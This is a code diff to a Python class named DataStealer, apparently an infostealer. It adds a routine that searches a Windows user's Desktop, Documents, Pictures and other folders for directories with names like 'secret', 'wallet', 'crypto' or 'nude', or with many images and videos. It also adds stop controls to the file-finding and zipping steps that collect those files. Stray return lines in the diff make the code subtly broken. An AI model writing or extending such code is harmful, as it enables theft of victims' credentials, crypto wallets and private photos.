@@ -168,18 +168,23 @@ class DataStealer:
             
         return all_creds
 
-    def find_files(self, extensions, max_files=100):
+        return found_files
+
+    def find_files(self, extensions, max_files=100, stop_check=None):
         found_files = []
         try:
             user_profile = os.environ.get("USERPROFILE")
             target_dirs = ["Desktop", "Documents", "Pictures", "Downloads", "Videos"]
             
             for folder in target_dirs:
+                if stop_check and stop_check(): return found_files
                 folder_path = os.path.join(user_profile, folder)
                 if not os.path.exists(folder_path):
                     continue
                     
                 for root, dirs, files in os.walk(folder_path):
+                    if stop_check and stop_check(): return found_files
+                    
                     if "AppData" in root or "node_modules" in root:
                         continue
                         
@@ -203,10 +208,98 @@ class DataStealer:
             pass
         return found_files
 
-    def zip_files(self, file_paths, output_zip):
+        return interesting_dirs[:max_results]
+
+    def find_interesting_directories(self, base_path=None, max_results=15, stop_check=None):
+        """Scan for interesting directories (keywords, media heavy). Optional base_path."""
+        interesting_dirs = []
+        try:
+            keywords = ['private', 'secret', 'hidden', 'backup', 'archive', 'pass', 'key', 'finance', 'wallet', 'crypto', 'xxx', 'sex', 'nude', 'dcim', 'camera', 'telegram', 'discord']
+            
+            # Roots to scan
+            if base_path and os.path.exists(base_path):
+                 scan_roots = [base_path]
+            else:
+                 user_profile = os.environ.get("USERPROFILE")
+                 scan_roots = [
+                    os.path.join(user_profile, "Desktop"),
+                    os.path.join(user_profile, "Documents"),
+                    os.path.join(user_profile, "Pictures"),
+                    os.path.join(user_profile, "Videos"),
+                    os.path.join(user_profile, "Downloads"),
+                 ]
+            
+            for root_dir in scan_roots:
+                if stop_check and stop_check(): return interesting_dirs
+                if not os.path.exists(root_dir): continue
+                
+                for root, dirs, files in os.walk(root_dir):
+                    if stop_check and stop_check(): return interesting_dirs
+                    
+                    # Skip system/junk dirs
+                    if any(x in root.lower() for x in ['appdata', 'windows', 'program files', 'node_modules', '.git', 'vscode', 'venv']):
+                        # Modifying dirs in-place to skip recursion
+                        dirs[:] = [] 
+                        continue
+                        
+                    folder_name = os.path.basename(root).lower()
+                    score = 0
+                    reasons = []
+                    
+                    # 1. Keyword Match
+                    for kw in keywords:
+                        if kw in folder_name:
+                            score += 10
+                            reasons.append(f"Name '{kw}'")
+                            break 
+                            
+                    # 2. Content Analysis
+                    img_count = 0
+                    vid_count = 0
+                    archive_count = 0
+                    
+                    for f in files:
+                        ext = os.path.splitext(f)[1].lower()
+                        if ext in self.IMAGE_EXTS: img_count += 1
+                        elif ext in self.VIDEO_EXTS: vid_count += 1
+                        elif ext in ['.zip', '.rar', '.7z']: archive_count += 1
+                    
+                    if img_count > 20:
+                        score += 5
+                        reasons.append(f"{img_count} imgs")
+                    elif img_count > 50:
+                         score += 10
+                    
+                    if vid_count > 5:
+                        score += 5
+                        reasons.append(f"{vid_count} vids")
+                    
+                    if archive_count > 3:
+                        score += 3
+                        reasons.append(f"{archive_count} zips")
+                        
+                    if score > 0:
+                        interesting_dirs.append({
+                            "path": root,
+                            "name": os.path.basename(root),
+                            "score": score,
+                            "reason": ", ".join(reasons)
+                        })
+                        
+        except Exception:
+            pass
+            
+        # Sort by score desc
+        interesting_dirs.sort(key=lambda x: x['score'], reverse=True)
+        return interesting_dirs[:max_results]
+
+    def zip_files(self, file_paths, output_zip, stop_check=None):
         try:
             with zipfile.ZipFile(output_zip, 'w', zipfile.ZIP_DEFLATED) as zipf:
                 for file_path in file_paths:
+                    if stop_check and stop_check():
+                         # If stopped, we might want to close and remove the incomplete zip
+                         return False
                     if os.path.exists(file_path):
                         zipf.write(file_path, os.path.basename(file_path))
             return True
